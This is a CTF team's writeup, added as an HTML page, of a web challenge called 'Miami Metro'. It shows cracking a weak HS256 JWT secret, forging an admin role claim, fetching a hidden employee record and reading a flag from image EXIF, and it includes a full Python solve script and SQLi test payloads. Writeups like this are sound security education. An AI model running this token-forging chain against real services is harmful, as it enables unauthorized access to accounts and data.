@@ -1,0 +1,343 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Miami Metro · L3m0n CTF 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A rockyou-word HS256 JWT secret lets you forge admin claims; the admin panel's own flag is a decoy, and the real flag sits in EXIF on a photo attached to a deliberately hidden employee record." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/l3m0n-ctf-2026.html">l3m0n-ctf-2026</a> <span aria-hidden="true">/</span> <span>miami-metro</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Miami Metro <span class="page-sub">cracked JWT secret unlocks a hidden Dexter record</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-web">web</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">L3m0n{c2d9f78e94d140e1f946ba1490d4b391}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<p>A live Flask &quot;Miami Metro Employee Portal,&quot; no handout, 15-minute instance
+TTL. The landing page boasts a &quot;new token-based authentication system&quot; and
+drops a pointed hint: &quot;something about Miami Metro doesn&#39;t quite add up.&quot;</p>
+
+<details class="wu-spoiler">
+      <summary>Hint 1</summary>
+      <div class="wu-spoiler-body"><p>The portal issues real JWTs. &quot;New&quot; and &quot;secure&quot; are two different claims.</p>
+</div>
+    </details>
+
+<details class="wu-spoiler">
+      <summary>Hint 2</summary>
+      <div class="wu-spoiler-body"><p>Getting <code>role: admin</code> is only step one. The admin panel hands you something
+flag-shaped - read what it says underneath before you submit it.</p>
+</div>
+    </details>
+<h2 id="recon"><a class="wu-anchor" href="#recon" aria-hidden="true">#</a>Recon</h2>
+<p><code>/robots.txt</code> disallows <code>/admin</code>. <code>/static/js/main.js</code> says tokens live in
+<code>localStorage</code> and ride in an <code>Authorization: Bearer</code> header - so this is JWT
+auth, not cookies. The API surface, from the scripts plus a wordlist sweep:</p>
+<figure class="wu-code wu-code-output" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-text">POST /api/register         POST /api/login
+GET  /api/me                GET  /api/team
+GET  /api/announcements     GET  /api/profile/files
+GET  /api/admin/overview    GET  /api/admin/employees
+GET  /api/admin/employees/&lt;id&gt;
+GET  /api/admin/employees/&lt;id&gt;/files/&lt;fid&gt;[/download]</code></pre>
+      
+    </figure><p>Registering gives a plain <code>role: user</code> account; every <code>/api/admin/*</code> route
+answers <code>403</code>.</p>
+
+<div class="wu-tabs" id="wu-tabs-9">
+      
+      <div class="wu-tabs-nav" role="tablist"><button type="button" class="wu-tab is-current" role="tab" aria-selected="true" id="wu-tabs-9-tab-0" aria-controls="wu-tabs-9-panel-0" data-tab="0">Dead ends worth naming</button><button type="button" class="wu-tab" role="tab" aria-selected="false" id="wu-tabs-9-tab-1" aria-controls="wu-tabs-9-panel-1" data-tab="1">The actual bug</button></div>
+      <div class="wu-tabs-body"><div class="wu-tabpanel is-current" role="tabpanel" id="wu-tabs-9-panel-0" aria-labelledby="wu-tabs-9-tab-0" data-tab="0"><ul>
+<li><strong>Mass assignment.</strong> <code>role</code>, <code>roles</code>, <code>is_admin</code>, <code>is_superuser</code>,
+<code>role_id</code>, <code>clearance</code> on register: all ignored, account stays <code>user</code>.</li>
+<li><strong>Duplicate-username takeover.</strong> Registering an existing admin&#39;s username
+(even with whitespace/unicode tricks) is refused; login is
+case-sensitive, so <code>D_Morgan</code> just creates an unrelated new account.</li>
+<li><strong>SQLi in login.</strong> Standard <code>&#39; OR &#39;1&#39;=&#39;1</code> payloads all return the same
+generic denial - the query is parameterized.</li>
+<li><strong>Header tricks.</strong> <code>X-Original-URL</code>, <code>X-Rewrite-URL</code>, <code>X-Forwarded-For</code>,
+cookie-borne tokens: none change the <code>403</code>.</li>
+</ul>
+</div><div class="wu-tabpanel" role="tabpanel" id="wu-tabs-9-panel-1" aria-labelledby="wu-tabs-9-tab-1" data-tab="1"><p>A real HS256 JWT comes back on login:</p>
+<figure class="wu-code" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">json</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-json"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;sub&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-number">7</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;username&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;...&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;role&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;user&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;iss&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;miami-metro-portal&quot;</span><span class="hljs-punctuation">,</span> ...<span class="hljs-punctuation">}</span></span></span></code></pre>
+      
+    </figure><p>The signing key is the rockyou word <code>trustno1</code>. The server verifies the
+signature (wrong key -&gt; <code>401</code>) but <strong>trusts the <code>role</code> claim for
+authorization</strong> and never re-reads it from the database.</p>
+</div></div>
+    </div>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-text">sub=7 (ours) role=user  -&gt; /api/admin/overview 403
+sub=7 (ours) role=admin -&gt; /api/admin/overview 200
+sub=1       role=admin, wrong secret -&gt; 401   (signature really is checked)</code></pre>
+      
+    </figure><h2 id="the-flag-is-one-record-deeper"><a class="wu-anchor" href="#the-flag-is-one-record-deeper" aria-hidden="true">#</a>The flag is one record deeper</h2>
+<p><code>/api/admin/overview</code> hands back a decoy on a silver platter:</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">json</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-json"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;flag&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;CTF{4dm1n_p4n3l_r34ch3d_bu7_th15_1sn7_17}&quot;</span><span class="hljs-punctuation">,</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"> <span class="hljs-attr">&quot;note&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;are you sure every employee in this department is who their file says they are?&quot;</span><span class="hljs-punctuation">}</span></span></span></code></pre>
+      
+    </figure>
+<div class="wu-admon wu-admon-pitfall">
+      <p class="wu-admon-h">Pitfall</p>
+      <p>That string isn&#39;t even <code>L3m0n{...}</code> format, which should already be a tell</p>
+<ul>
+<li>but it&#39;s tempting to submit the first flag-shaped thing an admin panel
+hands you. The note is the actual objective.</li>
+</ul>
+
+    </div>
+<p>The roster lists ids 1-4 and 6-7 - <strong>id 5 is missing</strong>. Fetching it directly:</p>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">json</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-json"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">GET /api/admin/employees/<span class="hljs-number">5</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;display_name&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;Bay Harbour Butcher&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;is_hidden&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-literal"><span class="hljs-keyword">true</span></span><span class="hljs-punctuation">,</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"> <span class="hljs-attr">&quot;bio&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;Record archived pending Internal Affairs review...&quot;</span><span class="hljs-punctuation">,</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"> <span class="hljs-attr">&quot;files&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-punctuation">[</span><span class="hljs-string">&quot;personal_notes.txt&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-string">&quot;doakes.jpg&quot;</span><span class="hljs-punctuation">]</span><span class="hljs-punctuation">}</span></span></span></code></pre>
+      
+    </figure>
+<div class="wu-admon wu-admon-insight">
+      <p class="wu-admon-h">Insight</p>
+      <p>&quot;Bay Harbour Butcher&quot; is Dexter Morgan&#39;s alter ego. The hidden employee
+record <em>is</em> the forensics analyst already sitting on the roster, just
+flagged <code>is_hidden</code> and skipped by the listing endpoint - a direct-object
+fetch finds it anyway. Its photo attachment carries the real flag in EXIF:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-text">exiftool -ImageDescription -s3 doakes.jpg
+L3m0n{c2d9f78e94d140e1f946ba1490d4b391}</code></pre>
+      
+    </figure>
+    </div>
+<p>Recovered three ways that agree: raw JPEG EXIF, the JSON base64 body of the
+file-download endpoint, and <code>exiftool</code> directly.</p>
+<h2 id="exploit-summary"><a class="wu-anchor" href="#exploit-summary" aria-hidden="true">#</a>Exploit summary</h2>
+<ol>
+<li>Register and log in for a JWT.</li>
+<li>Crack the HS256 key: <code>trustno1</code> (rockyou).</li>
+<li>Re-sign our own claims with <code>role: admin</code>.</li>
+<li>Fetch hidden record id 5 and its <code>doakes.jpg</code> attachment.</li>
+<li>Flag = that image&#39;s EXIF <code>ImageDescription</code>.</li>
+</ol>
+
+<details class="wu-spoiler">
+      <summary>Show the full solve script</summary>
+      <div class="wu-spoiler-body"><figure class="wu-code is-collapsible" data-lines="88">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">#!/usr/bin/env python3</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-string">&quot;&quot;&quot;Miami Metro - L3m0nCTF 2026 (Web, id 117) - solve script.</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-string">Chain</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-string">-----</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-string">1. Register + log in. The portal&#x27;s &quot;new token-based authentication system&quot;</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-string">   issues an HS256 JWT (Authorization: Bearer &lt;jwt&gt;).</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-string">2. The signing key is the rockyou word &#x27;trustno1&#x27; -&gt; crack it from our own token.</span></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"><span class="hljs-string">3. Forge a JWT with role=admin (the app trusts the claim; it only checks the</span></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc"><span class="hljs-string">   `sub` still resolves to a live user). GET /api/admin/overview -&gt; a DECOY flag</span></span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc"><span class="hljs-string">   (CTF{...}) plus a note: &quot;are you sure every employee is who their file says?&quot;.</span></span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc"><span class="hljs-string">4. The real roster omits user id 5: &quot;Bay Harbour Butcher&quot; (is_hidden, archived</span></span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"><span class="hljs-string">   pending IA review) = Dexter Morgan&#x27;s alter ego. Only admins can read it.</span></span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc"><span class="hljs-string">5. /api/admin/employees/5/files/2 -&gt; doakes.jpg; the flag sits in its EXIF</span></span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc"><span class="hljs-string">   ImageDescription.</span></span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc"><span class="hljs-string">Usage:  python3 solve.py &lt;instance-url&gt;</span></span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc"><span class="hljs-string">&quot;&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc"><span class="hljs-keyword">import</span> sys, re, json, time, hmac, base64, hashlib</span></span>
+<span class="wu-line" data-line="20"><span class="wu-ln">20</span><span class="wu-lc"><span class="hljs-keyword">import</span> urllib.request, urllib.error</span></span>
+<span class="wu-line" data-line="21"><span class="wu-ln">21</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="22"><span class="wu-ln">22</span><span class="wu-lc">ROCKYOU = <span class="hljs-string">&quot;/path/to/rockyou.txt&quot;</span></span></span>
+<span class="wu-line" data-line="23"><span class="wu-ln">23</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="24"><span class="wu-ln">24</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="25"><span class="wu-ln">25</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">req</span>(<span class="hljs-params">base, method, path, body=<span class="hljs-literal">None</span>, token=<span class="hljs-literal">None</span></span>):</span></span>
+<span class="wu-line" data-line="26"><span class="wu-ln">26</span><span class="wu-lc">    h = {<span class="hljs-string">&quot;Accept&quot;</span>: <span class="hljs-string">&quot;application/json&quot;</span>}</span></span>
+<span class="wu-line" data-line="27"><span class="wu-ln">27</span><span class="wu-lc">    <span class="hljs-keyword">if</span> token:</span></span>
+<span class="wu-line" data-line="28"><span class="wu-ln">28</span><span class="wu-lc">        h[<span class="hljs-string">&quot;Authorization&quot;</span>] = <span class="hljs-string">&quot;Bearer &quot;</span> + token</span></span>
+<span class="wu-line" data-line="29"><span class="wu-ln">29</span><span class="wu-lc">    data = json.dumps(body).encode() <span class="hljs-keyword">if</span> body <span class="hljs-keyword">is</span> <span class="hljs-keyword">not</span> <span class="hljs-literal">None</span> <span class="hljs-keyword">else</span> <span class="hljs-literal">None</span></span></span>
+<span class="wu-line" data-line="30"><span class="wu-ln">30</span><span class="wu-lc">    <span class="hljs-keyword">if</span> data:</span></span>
+<span class="wu-line" data-line="31"><span class="wu-ln">31</span><span class="wu-lc">        h[<span class="hljs-string">&quot;Content-Type&quot;</span>] = <span class="hljs-string">&quot;application/json&quot;</span></span></span>
+<span class="wu-line" data-line="32"><span class="wu-ln">32</span><span class="wu-lc">    r = urllib.request.Request(base + path, data=data, headers=h, method=method)</span></span>
+<span class="wu-line" data-line="33"><span class="wu-ln">33</span><span class="wu-lc">    <span class="hljs-keyword">try</span>:</span></span>
+<span class="wu-line" data-line="34"><span class="wu-ln">34</span><span class="wu-lc">        <span class="hljs-keyword">with</span> urllib.request.urlopen(r, timeout=<span class="hljs-number">20</span>) <span class="hljs-keyword">as</span> resp:</span></span>
+<span class="wu-line" data-line="35"><span class="wu-ln">35</span><span class="wu-lc">            <span class="hljs-keyword">return</span> resp.status, json.loads(resp.read())</span></span>
+<span class="wu-line" data-line="36"><span class="wu-ln">36</span><span class="wu-lc">    <span class="hljs-keyword">except</span> urllib.error.HTTPError <span class="hljs-keyword">as</span> e:</span></span>
+<span class="wu-line" data-line="37"><span class="wu-ln">37</span><span class="wu-lc">        <span class="hljs-keyword">return</span> e.code, json.loads(e.read())</span></span>
+<span class="wu-line" data-line="38"><span class="wu-ln">38</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="39"><span class="wu-ln">39</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="40"><span class="wu-ln">40</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">b64u</span>(<span class="hljs-params">b</span>):</span></span>
+<span class="wu-line" data-line="41"><span class="wu-ln">41</span><span class="wu-lc">    <span class="hljs-keyword">return</span> base64.urlsafe_b64encode(b).rstrip(<span class="hljs-string">b&quot;=&quot;</span>)</span></span>
+<span class="wu-line" data-line="42"><span class="wu-ln">42</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="43"><span class="wu-ln">43</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="44"><span class="wu-ln">44</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">crack_hs256</span>(<span class="hljs-params">token, wordlist</span>):</span></span>
+<span class="wu-line" data-line="45"><span class="wu-ln">45</span><span class="wu-lc">    h, p, s = token.split(<span class="hljs-string">&quot;.&quot;</span>)</span></span>
+<span class="wu-line" data-line="46"><span class="wu-ln">46</span><span class="wu-lc">    signing_input = (h + <span class="hljs-string">&quot;.&quot;</span> + p).encode()</span></span>
+<span class="wu-line" data-line="47"><span class="wu-ln">47</span><span class="wu-lc">    sig = base64.urlsafe_b64decode(s + <span class="hljs-string">&quot;==&quot;</span>)</span></span>
+<span class="wu-line" data-line="48"><span class="wu-ln">48</span><span class="wu-lc">    <span class="hljs-keyword">with</span> <span class="hljs-built_in">open</span>(wordlist, <span class="hljs-string">&quot;rb&quot;</span>, errors=<span class="hljs-string">&quot;ignore&quot;</span>) <span class="hljs-keyword">as</span> f:</span></span>
+<span class="wu-line" data-line="49"><span class="wu-ln">49</span><span class="wu-lc">        <span class="hljs-keyword">for</span> line <span class="hljs-keyword">in</span> f:</span></span>
+<span class="wu-line" data-line="50"><span class="wu-ln">50</span><span class="wu-lc">            key = line.rstrip(<span class="hljs-string">b&quot;\n&quot;</span>)</span></span>
+<span class="wu-line" data-line="51"><span class="wu-ln">51</span><span class="wu-lc">            <span class="hljs-keyword">if</span> hmac.new(key, signing_input, hashlib.sha256).digest() == sig:</span></span>
+<span class="wu-line" data-line="52"><span class="wu-ln">52</span><span class="wu-lc">                <span class="hljs-keyword">return</span> key</span></span>
+<span class="wu-line" data-line="53"><span class="wu-ln">53</span><span class="wu-lc">    <span class="hljs-keyword">return</span> <span class="hljs-literal">None</span></span></span>
+<span class="wu-line" data-line="54"><span class="wu-ln">54</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="55"><span class="wu-ln">55</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="56"><span class="wu-ln">56</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">resign</span>(<span class="hljs-params">payload, key</span>):</span></span>
+<span class="wu-line" data-line="57"><span class="wu-ln">57</span><span class="wu-lc">    header = b64u(json.dumps({<span class="hljs-string">&quot;alg&quot;</span>: <span class="hljs-string">&quot;HS256&quot;</span>, <span class="hljs-string">&quot;typ&quot;</span>: <span class="hljs-string">&quot;JWT&quot;</span>}).encode())</span></span>
+<span class="wu-line" data-line="58"><span class="wu-ln">58</span><span class="wu-lc">    body = b64u(json.dumps(payload).encode())</span></span>
+<span class="wu-line" data-line="59"><span class="wu-ln">59</span><span class="wu-lc">    signing_input = header + <span class="hljs-string">b&quot;.&quot;</span> + body</span></span>
+<span class="wu-line" data-line="60"><span class="wu-ln">60</span><span class="wu-lc">    sig = b64u(hmac.new(key, signing_input, hashlib.sha256).digest())</span></span>
+<span class="wu-line" data-line="61"><span class="wu-ln">61</span><span class="wu-lc">    <span class="hljs-keyword">return</span> (signing_input + <span class="hljs-string">b&quot;.&quot;</span> + sig).decode()</span></span>
+<span class="wu-line" data-line="62"><span class="wu-ln">62</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="63"><span class="wu-ln">63</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="64"><span class="wu-ln">64</span><span class="wu-lc">base = sys.argv[<span class="hljs-number">1</span>].rstrip(<span class="hljs-string">&quot;/&quot;</span>)</span></span>
+<span class="wu-line" data-line="65"><span class="wu-ln">65</span><span class="wu-lc">uname = <span class="hljs-string">&quot;nx_&quot;</span> + <span class="hljs-built_in">str</span>(<span class="hljs-built_in">int</span>(time.time()))</span></span>
+<span class="wu-line" data-line="66"><span class="wu-ln">66</span><span class="wu-lc">req(base, <span class="hljs-string">&quot;POST&quot;</span>, <span class="hljs-string">&quot;/api/register&quot;</span>, {<span class="hljs-string">&quot;username&quot;</span>: uname, <span class="hljs-string">&quot;password&quot;</span>: <span class="hljs-string">&quot;x&quot;</span>, <span class="hljs-string">&quot;display_name&quot;</span>: <span class="hljs-string">&quot;nx&quot;</span>})</span></span>
+<span class="wu-line" data-line="67"><span class="wu-ln">67</span><span class="wu-lc">_, login = req(base, <span class="hljs-string">&quot;POST&quot;</span>, <span class="hljs-string">&quot;/api/login&quot;</span>, {<span class="hljs-string">&quot;username&quot;</span>: uname, <span class="hljs-string">&quot;password&quot;</span>: <span class="hljs-string">&quot;x&quot;</span>})</span></span>
+<span class="wu-line" data-line="68"><span class="wu-ln">68</span><span class="wu-lc">token = login[<span class="hljs-string">&quot;token&quot;</span>]</span></span>
+<span class="wu-line" data-line="69"><span class="wu-ln">69</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="70"><span class="wu-ln">70</span><span class="wu-lc">key = crack_hs256(token, ROCKYOU)</span></span>
+<span class="wu-line" data-line="71"><span class="wu-ln">71</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;key:&quot;</span>, key)</span></span>
+<span class="wu-line" data-line="72"><span class="wu-ln">72</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="73"><span class="wu-ln">73</span><span class="wu-lc">h, p, s = token.split(<span class="hljs-string">&quot;.&quot;</span>)</span></span>
+<span class="wu-line" data-line="74"><span class="wu-ln">74</span><span class="wu-lc">payload = json.loads(base64.urlsafe_b64decode(p + <span class="hljs-string">&quot;==&quot;</span>))</span></span>
+<span class="wu-line" data-line="75"><span class="wu-ln">75</span><span class="wu-lc">payload[<span class="hljs-string">&quot;role&quot;</span>] = <span class="hljs-string">&quot;admin&quot;</span></span></span>
+<span class="wu-line" data-line="76"><span class="wu-ln">76</span><span class="wu-lc">admin_token = resign(payload, key)</span></span>
+<span class="wu-line" data-line="77"><span class="wu-ln">77</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="78"><span class="wu-ln">78</span><span class="wu-lc">_, overview = req(base, <span class="hljs-string">&quot;GET&quot;</span>, <span class="hljs-string">&quot;/api/admin/overview&quot;</span>, token=admin_token)</span></span>
+<span class="wu-line" data-line="79"><span class="wu-ln">79</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;decoy:&quot;</span>, overview[<span class="hljs-string">&quot;flag&quot;</span>])</span></span>
+<span class="wu-line" data-line="80"><span class="wu-ln">80</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="81"><span class="wu-ln">81</span><span class="wu-lc">_, emp5 = req(base, <span class="hljs-string">&quot;GET&quot;</span>, <span class="hljs-string">&quot;/api/admin/employees/5&quot;</span>, token=admin_token)</span></span>
+<span class="wu-line" data-line="82"><span class="wu-ln">82</span><span class="wu-lc">file_id = <span class="hljs-built_in">next</span>(f[<span class="hljs-string">&quot;id&quot;</span>] <span class="hljs-keyword">for</span> f <span class="hljs-keyword">in</span> emp5[<span class="hljs-string">&quot;files&quot;</span>] <span class="hljs-keyword">if</span> f[<span class="hljs-string">&quot;name&quot;</span>] == <span class="hljs-string">&quot;doakes.jpg&quot;</span>)</span></span>
+<span class="wu-line" data-line="83"><span class="wu-ln">83</span><span class="wu-lc">status, img_resp = req(base, <span class="hljs-string">&quot;GET&quot;</span>, <span class="hljs-string">f&quot;/api/admin/employees/5/files/<span class="hljs-subst">{file_id}</span>/download&quot;</span>, token=admin_token)</span></span>
+<span class="wu-line" data-line="84"><span class="wu-ln">84</span><span class="wu-lc">img = base64.b64decode(img_resp[<span class="hljs-string">&quot;data&quot;</span>])</span></span>
+<span class="wu-line" data-line="85"><span class="wu-ln">85</span><span class="wu-lc"><span class="hljs-built_in">open</span>(<span class="hljs-string">&quot;doakes.jpg&quot;</span>, <span class="hljs-string">&quot;wb&quot;</span>).write(img)</span></span>
+<span class="wu-line" data-line="86"><span class="wu-ln">86</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="87"><span class="wu-ln">87</span><span class="wu-lc">m = re.search(<span class="hljs-string">rb&quot;L3m0n\{[0-9a-f]{32}\}&quot;</span>, img)</span></span>
+<span class="wu-line" data-line="88"><span class="wu-ln">88</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;FLAG:&quot;</span>, m.group(<span class="hljs-number">0</span>).decode() <span class="hljs-keyword">if</span> m <span class="hljs-keyword">else</span> <span class="hljs-string">&quot;run exiftool on doakes.jpg&quot;</span>)</span></span></code></pre>
+      <button type="button" class="wu-code-more" aria-expanded="false" data-more="+76 lines" data-less="show less">+76 lines</button>
+    </figure></div>
+    </details>
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#recon">Recon</a></li><li><a href="#the-flag-is-one-record-deeper">The flag is one record deeper</a></li><li><a href="#exploit-summary">Exploit summary</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="almost-random.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">Almost Random</span></a>
+    <a class="wu-pager-link wu-pager-next" href="snipsnip.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">SnipSnip</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
